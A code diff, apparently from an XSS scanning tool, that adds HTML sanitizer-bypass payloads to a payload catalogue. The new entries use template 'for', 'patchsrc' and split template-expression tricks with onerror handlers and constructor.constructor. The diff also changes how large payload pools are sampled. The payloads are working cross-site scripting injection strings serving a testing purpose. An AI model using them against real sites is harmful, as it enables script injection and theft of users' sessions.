@@ -145,6 +145,13 @@ DEFAULT_PAYLOADS: Dict[str, List[str]] = {
         "<textarea><p title=\"</textarea><img src=x onerror=\"{m}\">",
         "<select><button><selectedcontent></selectedcontent></button><option selected><img src=x onerror=\"{m}\">x</option></select>",
         "<svg>" * 600 + "<style><img src=x onerror=\"{m}\">",
+        # Declarative partial updates: engine teleports template content
+        # into a foreign-content target after sanitization (Chrome 150+).
+        "<template for=\"x\"><style><img src=x onerror={m}></style></template>",
+        "<template patchsrc=\"data:text/html,<img src=x onerror={m}>\"></template>",
+        # Template-expression reassembly across a removed element:
+        # "{<x></x>{...}<x></x>}" joins into "{{...}}" after sanitizer cleanup.
+        "<div>{<x></x>{constructor.constructor('return {m}')()}<x></x>}</div>",
     ],
     "attr_double": [
         "\" onmouseover=\"{m}\" x=\"",
@@ -767,7 +774,11 @@ class PayloadEngine:
             size = len(pool)
             quota = min(quota, size)
             picked = 0
-            if size > quota * 4:
+            # Only large pools (LazyXss/catalog) are sampled; small curated
+            # pools stay sequential so the first payloads are deterministic
+            # (sampling a 19-entry curated pool at limit=4 could otherwise
+            # skip the plain executable shapes entirely).
+            if size > max(64, quota * 4):
                 for index in random.sample(range(size), min(size, quota * 4)):
                     item = pool[index]
                     if item in used:
